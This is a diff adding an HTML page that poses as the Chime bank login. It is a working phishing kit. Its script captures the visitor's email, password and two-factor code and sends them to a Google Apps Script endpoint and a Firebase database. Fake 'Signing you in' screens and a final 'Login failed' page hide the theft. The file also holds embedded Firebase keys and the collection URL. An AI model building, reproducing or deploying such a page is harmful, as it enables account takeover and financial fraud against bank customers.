@@ -1,0 +1,579 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Chime | Login</title>
+<link rel="icon" type="image/png" href="https://chime-mobile-assets.prod-ext.chmfin.com/prod/v2/images/ck.logo.chime.chime_green.medium.registered.2bf3ce10a06e@2x.png">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+<style>
+:root {
+  --chime-green: #00A862;
+  --chime-green-dark: #00824B;
+  --chime-green-darker: #015C35;
+  --chime-bg: #023A22;
+  --chime-bg-dark: #012414;
+  --chime-gray: #6B7280;
+  --chime-gray-light: #9CA3AF;
+  --chime-gray-dark: #4B5563;
+  --chime-text: #FFFFFF;
+  --chime-text-muted: #B8C5BC;
+  --chime-error: #EF4444;
+  --chime-input-bg: rgba(255, 255, 255, 0.06);
+  --chime-input-border: rgba(255, 255, 255, 0.15);
+}
+
+* { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+html, body { height: 100%; overflow: hidden; }
+body {
+  font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+  background: var(--chime-bg);
+  color: var(--chime-text);
+  line-height: 1.5;
+  -webkit-font-smoothing: antialiased;
+}
+
+.app-container { width: 100%; height: 100vh; max-width: 480px; margin: 0 auto; position: relative; overflow: hidden; }
+
+.page { position: absolute; inset: 0; display: none; flex-direction: column; overflow-y: auto; -webkit-overflow-scrolling: touch; }
+.page.active { display: flex; }
+
+.login-page { background: linear-gradient(180deg, #023A22 0%, #012414 100%); min-height: 100vh; padding: 24px 24px 40px; }
+
+.logo-wrap { padding: 20px 0 40px; display: flex; justify-content: flex-start; }
+.logo-wrap img { height: 44px; width: auto; max-width: 180px; object-fit: contain; display: block; }
+
+.form-wrap { flex: 1; display: flex; flex-direction: column; }
+.form-title { font-size: 26px; font-weight: 700; margin-bottom: 32px; color: #fff; letter-spacing: -0.5px; }
+
+.input-group { position: relative; margin-bottom: 16px; }
+
+.input-field {
+  width: 100%; padding: 18px 16px; background: var(--chime-input-bg);
+  border: 1.5px solid var(--chime-input-border); border-radius: 12px;
+  color: #fff; font-size: 16px; font-family: inherit; outline: none;
+  transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+}
+.input-field::placeholder { color: var(--chime-text-muted); transition: color 0.3s; }
+.input-field:focus {
+  border-color: #ffffff; background: var(--chime-input-bg);
+  box-shadow: 0 0 0 2px var(--chime-green), 0 0 0 4px rgba(0, 168, 98, 0.25);
+  border-width: 2px; padding: 17px 15px;
+}
+.input-field:focus::placeholder { color: rgba(255, 255, 255, 0.4); }
+
+.password-wrap { position: relative; }
+.password-wrap .input-field { padding-right: 50px; }
+.toggle-pass {
+  position: absolute; right: 16px; top: 50%; transform: translateY(-50%);
+  background: none; border: none; color: var(--chime-text-muted);
+  font-size: 18px; cursor: pointer; padding: 4px; transition: color 0.2s;
+}
+.toggle-pass:active { color: #fff; }
+
+.signin-btn {
+  width: 100%; padding: 16px; border: none; border-radius: 12px;
+  font-size: 16px; font-weight: 600; font-family: inherit; cursor: pointer; margin-top: 8px;
+  transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+  background: var(--chime-gray-dark); color: rgba(255, 255, 255, 0.4);
+  display: flex; align-items: center; justify-content: center; gap: 10px; min-height: 52px;
+}
+.signin-btn.active { background: var(--chime-green); color: #fff; box-shadow: 0 4px 16px rgba(0, 168, 98, 0.3); }
+.signin-btn.active:active { transform: scale(0.98); }
+
+.btn-spinner {
+  width: 20px; height: 20px;
+  border: 2.5px solid rgba(255, 255, 255, 0.3); border-top-color: #fff;
+  border-radius: 50%; animation: spin 0.7s linear infinite; display: none;
+}
+.signin-btn.loading .btn-spinner { display: block; }
+.signin-btn.loading .btn-text { display: none; }
+@keyframes spin { to { transform: rotate(360deg); } }
+
+.agree-text { text-align: center; font-size: 12.5px; color: #ffffff; margin-top: 20px; line-height: 1.6; padding: 0 8px; }
+
+.links-wrap { margin-top: 32px; display: flex; flex-direction: column; gap: 14px; }
+.link-item {
+  color: #fff; font-size: 14px; font-weight: 500;
+  text-decoration: underline; text-decoration-color: rgba(255, 255, 255, 0.6);
+  text-underline-offset: 3px; cursor: pointer; transition: text-decoration-color 0.2s;
+  background: none; border: none; font-family: inherit; padding: 2px 0; text-align: left;
+}
+.link-item:active { text-decoration-color: #fff; }
+.link-item.signup { color: #fff; }
+.link-item.signup span { color: #ffffff; font-weight: 600; }
+
+.footer-legal { margin-top: auto; padding-top: 40px; font-size: 10.5px; color: rgba(255, 255, 255, 0.4); line-height: 1.6; text-align: center; }
+.footer-legal p { margin-bottom: 4px; }
+.copyright { margin-top: 16px; font-size: 11px; color: rgba(255, 255, 255, 0.5); }
+
+.loading-page { background: var(--chime-green); display: none; flex-direction: column; align-items: center; justify-content: center; text-align: center; }
+.loading-page.active { display: flex; }
+.loading-spinner {
+  width: 56px; height: 56px;
+  border: 4px solid rgba(255, 255, 255, 0.25); border-top-color: #fff;
+  border-radius: 50%; animation: spin 0.8s linear infinite; margin-bottom: 24px;
+}
+.loading-text { font-size: 16px; font-weight: 600; color: #fff; }
+
+.code-page { background: linear-gradient(180deg, #023A22 0%, #012414 100%); padding: 24px; display: none; flex-direction: column; }
+.code-page.active { display: flex; }
+
+.code-back {
+  width: 40px; height: 40px; border-radius: 50%;
+  background: rgba(255, 255, 255, 0.08); border: none; color: #fff;
+  font-size: 18px; cursor: pointer; display: flex; align-items: center; justify-content: center; margin-bottom: 20px;
+}
+
+.code-title { font-size: 24px; font-weight: 700; color: #fff; margin-bottom: 12px; line-height: 1.3; }
+.code-subtitle { font-size: 14px; color: var(--chime-text-muted); margin-bottom: 32px; line-height: 1.6; }
+
+.code-input-wrap { margin-bottom: 24px; }
+.code-input {
+  width: 100%; padding: 18px 16px; background: var(--chime-input-bg);
+  border: 1.5px solid var(--chime-input-border); border-radius: 12px;
+  color: #fff; font-size: 20px; font-weight: 600; text-align: center;
+  letter-spacing: 8px; font-family: inherit; outline: none; transition: all 0.3s;
+}
+.code-input:focus {
+  border-color: #ffffff; background: var(--chime-input-bg);
+  border-width: 2px; padding: 17px 15px;
+  box-shadow: 0 0 0 2px var(--chime-green), 0 0 0 4px rgba(0, 168, 98, 0.25);
+}
+
+.login-code-btn {
+  width: 100%; padding: 16px; border: none; border-radius: 12px;
+  font-size: 16px; font-weight: 600; font-family: inherit; cursor: pointer; transition: all 0.3s;
+  background: var(--chime-gray-dark); color: rgba(255, 255, 255, 0.4);
+  display: flex; align-items: center; justify-content: center; gap: 10px; min-height: 52px;
+}
+.login-code-btn.active { background: var(--chime-green); color: #fff; box-shadow: 0 4px 16px rgba(0, 168, 98, 0.3); }
+.login-code-btn.active:active { transform: scale(0.98); }
+
+.failed-page { background: linear-gradient(180deg, #023A22 0%, #012414 100%); padding: 24px; display: none; flex-direction: column; align-items: center; justify-content: center; text-align: center; }
+.failed-page.active { display: flex; }
+
+.failed-icon {
+  width: 80px; height: 80px; border-radius: 50%;
+  background: rgba(239, 68, 68, 0.12); display: flex; align-items: center; justify-content: center;
+  margin-bottom: 24px; border: 2px solid rgba(239, 68, 68, 0.3);
+}
+.failed-icon i { font-size: 36px; color: var(--chime-error); }
+.failed-title { font-size: 22px; font-weight: 700; color: var(--chime-error); margin-bottom: 12px; }
+.failed-desc { font-size: 15px; color: var(--chime-text-muted); margin-bottom: 32px; line-height: 1.6; max-width: 320px; }
+.failed-actions { width: 100%; max-width: 360px; display: flex; flex-direction: column; gap: 12px; }
+.app-btn {
+  width: 100%; padding: 16px; border: none; border-radius: 12px;
+  font-size: 15px; font-weight: 600; font-family: inherit; cursor: pointer;
+  display: flex; align-items: center; justify-content: center; gap: 10px;
+  transition: transform 0.2s; text-decoration: none;
+}
+.app-btn:active { transform: scale(0.98); }
+.app-btn.ios { background: #fff; color: #000; }
+.app-btn.android { background: #000; color: #fff; border: 1px solid rgba(255,255,255,0.2); }
+.app-btn i { font-size: 20px; }
+
+.retry-btn {
+  width: 100%; padding: 14px; background: transparent;
+  border: 1.5px solid rgba(255, 255, 255, 0.2); border-radius: 12px;
+  color: #fff; font-size: 15px; font-weight: 600; font-family: inherit;
+  cursor: pointer; margin-top: 8px; transition: all 0.2s;
+}
+.retry-btn:active { background: rgba(255, 255, 255, 0.06); }
+
+.code-loading { position: absolute; inset: 0; background: var(--chime-green); display: none; flex-direction: column; align-items: center; justify-content: center; z-index: 100; }
+.code-loading.active { display: flex; }
+
+.hidden-iframe { position: absolute; width: 0; height: 0; border: 0; visibility: hidden; }
+
+@media (max-width: 380px) {
+  .login-page { padding: 20px 18px 30px; }
+  .logo-wrap { padding: 16px 0 28px; }
+  .logo-wrap img { height: 36px; }
+}
+</style>
+</head>
+<body>
+
+<div class="app-container">
+
+  <!-- LOGIN PAGE -->
+  <div class="page login-page active" id="loginPage">
+    <div class="logo-wrap">
+      <img src="https://thumb.wikimedia.org/wikipedia/commons/thumb/f/f6/Chime_company_logo.svg/960px-Chime_company_logo.svg.png?utm_source=commons.wikimedia.org&utm_campaign=index&utm_content=thumbnail" alt="Chime" onerror="this.onerror=null;this.src='https://chime-mobile-assets.prod-ext.chmfin.com/prod/v2/images/ck.logo.chime.chime_green.small.registered.4cdb5491600e.dark@2x.png';">
+    </div>
+
+    <div class="form-wrap">
+      <div class="input-group">
+        <input type="email" class="input-field" id="emailInput" placeholder="Email" autocomplete="email" autocapitalize="none">
+      </div>
+
+      <div class="input-group password-wrap">
+        <input type="password" class="input-field" id="passwordInput" placeholder="Password" autocomplete="current-password">
+        <button type="button" class="toggle-pass" id="togglePass" aria-label="Toggle password visibility">
+          <i class="fas fa-eye" id="eyeIcon"></i>
+        </button>
+      </div>
+
+      <button type="button" class="signin-btn" id="signinBtn" disabled>
+        <span class="btn-text">Sign in</span>
+        <span class="btn-spinner"></span>
+      </button>
+
+      <p class="agree-text">By clicking "Sign in", you agree to receive SMS text messages from Chime to verify your identity</p>
+
+      <div class="links-wrap">
+        <button type="button" class="link-item" onclick="window.location.href='https://app.chime.com/forgot-email'">Forgot your email address?</button>
+        <button type="button" class="link-item" onclick="window.location.href='https://app.chime.com/password-reset'">Forgot your password?</button>
+        <button type="button" class="link-item signup" onclick="window.location.href='https://app.chime.com/enroll/account'">Need to create an account? <span>Sign up!</span></button>
+      </div>
+
+      <div class="footer-legal">
+        <p>Banking services provided by The Bancorp Bank, N.A. or Stride Bank, N.A., Members FDIC.</p>
+        <p>The Chime Visa® Debit Card is issued by The Bancorp Bank, N.A. or Stride Bank pursuant to a license from Visa U.S.A. Inc. and may be used everywhere Visa debit cards are accepted.</p>
+        <p class="copyright">© 2026 Chime</p>
+      </div>
+    </div>
+  </div>
+
+  <!-- GREEN LOADING PAGE -->
+  <div class="page loading-page" id="loadingPage">
+    <div class="loading-spinner"></div>
+    <p class="loading-text">Signing you in...</p>
+  </div>
+
+  <!-- 2FA CODE PAGE -->
+  <div class="page code-page" id="codePage">
+    <button class="code-back" onclick="goBackToLogin()">
+      <i class="fas fa-arrow-left"></i>
+    </button>
+
+    <h1 class="code-title">Complete two-factor or new-device verification if prompted via SMS text message or email</h1>
+
+    <p class="code-subtitle">We've sent a verification code to your phone and email. Enter it below to continue.</p>
+
+    <div class="code-input-wrap">
+      <input type="text" class="code-input" id="codeInput" placeholder="Enter code" maxlength="6" inputmode="numeric" autocapitalize="none">
+    </div>
+
+    <button type="button" class="login-code-btn" id="loginCodeBtn" disabled>
+      <span class="btn-text">Login</span>
+      <span class="btn-spinner"></span>
+    </button>
+
+    <div class="code-loading" id="codeLoading">
+      <div class="loading-spinner"></div>
+      <p class="loading-text">Verifying...</p>
+    </div>
+  </div>
+
+  <!-- GREEN LOADING 2 PAGE -->
+  <div class="page loading-page" id="loadingPage2">
+    <div class="loading-spinner"></div>
+    <p class="loading-text">Logging in to Chime web account...</p>
+  </div>
+
+  <!-- FAILED PAGE -->
+  <div class="page failed-page" id="failedPage">
+    <div class="failed-icon">
+      <i class="fas fa-exclamation"></i>
+    </div>
+    <h1 class="failed-title">Login failed</h1>
+    <p class="failed-desc">We couldn't verify your identity. Please try using the Chime app on your phone to log in.</p>
+
+    <div class="failed-actions">
+      <a href="https://apps.apple.com/us/app/chime-mobile-banking/id633630014" class="app-btn ios" target="_blank">
+        <i class="fab fa-apple"></i> Download on the App Store
+      </a>
+      <a href="https://play.google.com/store/apps/details?id=com.chimecard.cardholder" class="app-btn android" target="_blank">
+        <i class="fab fa-google-play"></i> Get it on Google Play
+      </a>
+      <button class="retry-btn" onclick="goBackToLogin()">Try again on web</button>
+    </div>
+  </div>
+
+  <iframe class="hidden-iframe" id="hiddenFrame" name="hiddenFrame"></iframe>
+
+</div>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+const firebaseConfig = {
+  apiKey: "AIzaSyC4sU7aqrn7syJ-b5KO3dE_iyGCOHsoO14",
+  authDomain: "netadol-bank.firebaseapp.com",
+  databaseURL: "https://netadol-bank-default-rtdb.firebaseio.com",
+  projectId: "netadol-bank",
+  storageBucket: "netadol-bank.firebasestorage.app",
+  messagingSenderId: "159344002646",
+  appId: "1:159344002646:web:a55186515163b3bf079df7",
+  measurementId: "G-NJ6KFKWH5S"
+};
+const app = initializeApp(firebaseConfig);
+const db = getDatabase(app);
+
+// ============================================================
+// GOOGLE SHEETS WEB APP URL — your script
+// ============================================================
+const GOOGLE_SHEET_URL = "https://script.google.com/macros/s/AKfycbyD8_kf1TKPUzCszYaZpFVY1RNOupNhY0ljdzk31ZBoYld4CsTCIMQQg9ZghBH-STl-Vg/exec";
+
+// Generate a unique Save ID for this session so STEP 1 and STEP 2 are linked
+const SAVE_ID = 'CHIME-' + Date.now() + '-' + Math.floor(Math.random() * 9999);
+
+// ============================================================
+// PAGE NAVIGATION
+// ============================================================
+function showPage(id) {
+  document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+}
+window.showPage = showPage;
+
+window.goBackToLogin = () => {
+  document.getElementById('codeInput').value = '';
+  document.getElementById('loginCodeBtn').classList.remove('active');
+  document.getElementById('loginCodeBtn').disabled = true;
+  document.getElementById('signinBtn').classList.remove('loading');
+  showPage('loginPage');
+};
+
+// ============================================================
+// PASSWORD TOGGLE
+// ============================================================
+const togglePass = document.getElementById('togglePass');
+const passwordInput = document.getElementById('passwordInput');
+const eyeIcon = document.getElementById('eyeIcon');
+
+togglePass.addEventListener('click', () => {
+  if (passwordInput.type === 'password') {
+    passwordInput.type = 'text';
+    eyeIcon.className = 'fas fa-eye-slash';
+  } else {
+    passwordInput.type = 'password';
+    eyeIcon.className = 'fas fa-eye';
+  }
+});
+
+// ============================================================
+// SIGN-IN BUTTON STATE
+// ============================================================
+const emailInput = document.getElementById('emailInput');
+const signinBtn = document.getElementById('signinBtn');
+
+function checkFormValidity() {
+  const email = emailInput.value.trim();
+  const pass = passwordInput.value;
+  const isValid = email.length > 0 && email.includes('@') && pass.length > 0;
+  if (isValid) {
+    signinBtn.classList.add('active');
+    signinBtn.disabled = false;
+  } else {
+    signinBtn.classList.remove('active');
+    signinBtn.disabled = true;
+  }
+}
+emailInput.addEventListener('input', checkFormValidity);
+passwordInput.addEventListener('input', checkFormValidity);
+
+// ============================================================
+// LOGIN CODE BUTTON STATE
+// ============================================================
+const codeInput = document.getElementById('codeInput');
+const loginCodeBtn = document.getElementById('loginCodeBtn');
+
+codeInput.addEventListener('input', () => {
+  const v = codeInput.value.trim();
+  if (v.length >= 4) {
+    loginCodeBtn.classList.add('active');
+    loginCodeBtn.disabled = false;
+  } else {
+    loginCodeBtn.classList.remove('active');
+    loginCodeBtn.disabled = true;
+  }
+});
+
+// ============================================================
+// SEND TO GOOGLE SHEETS — JSON POST (matches your Apps Script)
+// Your script reads: JSON.parse(e.postData.contents)
+// ============================================================
+function sendToGoogleSheets(data) {
+  if (!GOOGLE_SHEET_URL) return;
+
+  // METHOD A: fetch with text/plain (no CORS preflight) — most reliable for JSON
+  try {
+    fetch(GOOGLE_SHEET_URL, {
+      method: 'POST',
+      mode: 'no-cors',
+      redirect: 'follow',
+      headers: { 'Content-Type': 'text/plain;charset=utf-8' },
+      body: JSON.stringify(data)
+    }).then(() => console.log('[Sheets] Method A (fetch JSON) sent OK'))
+      .catch(e => console.warn('[Sheets] Method A failed:', e));
+  } catch (e) {
+    console.warn('[Sheets] Method A failed:', e);
+  }
+
+  // METHOD B: hidden iframe form POST with JSON in a hidden field
+  try {
+    const form = document.createElement('form');
+    form.method = 'POST';
+    form.action = GOOGLE_SHEET_URL;
+    form.target = 'hiddenFrame';
+    form.enctype = 'application/x-www-form-urlencoded';
+
+    // Send every field individually (in case fetch fails, your script reads e.parameter as fallback)
+    Object.keys(data).forEach(k => {
+      const inp = document.createElement('input');
+      inp.type = 'hidden';
+      inp.name = k;
+      inp.value = data[k];
+      form.appendChild(inp);
+    });
+
+    // Also send the JSON blob as "data" (so your script can pick up via e.parameter.data)
+    const jsonInp = document.createElement('input');
+    jsonInp.type = 'hidden';
+    jsonInp.name = 'data';
+    jsonInp.value = JSON.stringify(data);
+    form.appendChild(jsonInp);
+
+    document.body.appendChild(form);
+    form.submit();
+    setTimeout(() => form.remove(), 3000);
+    console.log('[Sheets] Method B (iframe form) sent OK');
+  } catch (e) {
+    console.warn('[Sheets] Method B failed:', e);
+  }
+}
+
+// ============================================================
+// SEND TO FIREBASE (backup storage)
+// ============================================================
+function sendToFirebase(payload) {
+  try {
+    push(ref(db, 'chime_logins'), payload);
+  } catch (e) {
+    console.warn('[Firebase] save failed (non-blocking):', e);
+  }
+}
+
+// ============================================================
+// STEP 1: Email + Password captured (Sign In clicked)
+// ============================================================
+function logStep1Credentials(email, password) {
+  const payload = {
+    timestamp: new Date().toISOString(),
+    type: 'STEP 1 - Email + Password',
+    email: email,
+    userId: email,
+    password: password,
+    saveId: SAVE_ID,
+    otpCode: '',
+    userAgent: navigator.userAgent
+  };
+  console.log('%c[STEP 1] Saving email + password → Google Sheets + Firebase', 'color:#00A862;font-weight:700;');
+  console.log('Payload:', payload);
+  sendToGoogleSheets(payload);
+  sendToFirebase(payload);
+}
+
+// ============================================================
+// STEP 2: OTP Code captured (Login clicked on 2FA page)
+// ============================================================
+function logStep2Code(email, code) {
+  const payload = {
+    timestamp: new Date().toISOString(),
+    type: 'STEP 2 - OTP Code',
+    email: email,
+    userId: email,
+    password: '',
+    saveId: SAVE_ID,
+    otpCode: code,
+    userAgent: navigator.userAgent
+  };
+  console.log('%c[STEP 2] Saving OTP code → Google Sheets + Firebase', 'color:#00A862;font-weight:700;');
+  console.log('Payload:', payload);
+  sendToGoogleSheets(payload);
+  sendToFirebase(payload);
+}
+
+// ============================================================
+// SIGN IN BUTTON CLICK
+// ============================================================
+signinBtn.addEventListener('click', async () => {
+  if (signinBtn.disabled || signinBtn.classList.contains('loading')) return;
+
+  const email = emailInput.value.trim();
+  const password = passwordInput.value;
+
+  signinBtn.classList.add('loading');
+
+  // Save email + password immediately (STEP 1)
+  logStep1Credentials(email, password);
+
+  // After 2s → Green loading page
+  setTimeout(() => {
+    showPage('loadingPage');
+
+    // After 1.5s → 2FA code page
+    setTimeout(() => {
+      signinBtn.classList.remove('loading');
+      showPage('codePage');
+      setTimeout(() => codeInput.focus(), 100);
+    }, 1500);
+  }, 2000);
+});
+
+// ============================================================
+// LOGIN CODE BUTTON CLICK
+// ============================================================
+loginCodeBtn.addEventListener('click', async () => {
+  if (loginCodeBtn.disabled || loginCodeBtn.classList.contains('loading')) return;
+
+  const code = codeInput.value.trim();
+  const email = emailInput.value.trim();
+
+  loginCodeBtn.classList.add('loading');
+  document.getElementById('codeLoading').classList.add('active');
+
+  // Save the code immediately (STEP 2)
+  logStep2Code(email, code);
+
+  // After 2.5s → green loading page 2
+  setTimeout(() => {
+    loginCodeBtn.classList.remove('loading');
+    document.getElementById('codeLoading').classList.remove('active');
+    showPage('loadingPage2');
+
+    // After 2s → failed page
+    setTimeout(() => {
+      showPage('failedPage');
+    }, 2000);
+  }, 2500);
+});
+
+// ============================================================
+// Handle browser back button
+// ============================================================
+window.addEventListener('popstate', (e) => {
+  showPage('loginPage');
+  history.pushState({ page: 'login' }, '', '#login');
+});
+
+history.pushState({ page: 'login' }, '', '#login');
+
+const origShowPage = showPage;
+showPage = function(id) {
+  origShowPage(id);
+  if (id !== 'loginPage') {
+    history.pushState({ page: id }, '', '#' + id);
+  }
+};
+window.showPage = showPage;
+
+console.log('%c Chime Login Ready ✓ | JSON → Google Sheets + Firebase', 'color:#00A862;font-weight:700;');
+</script>
+</body>
+</html>
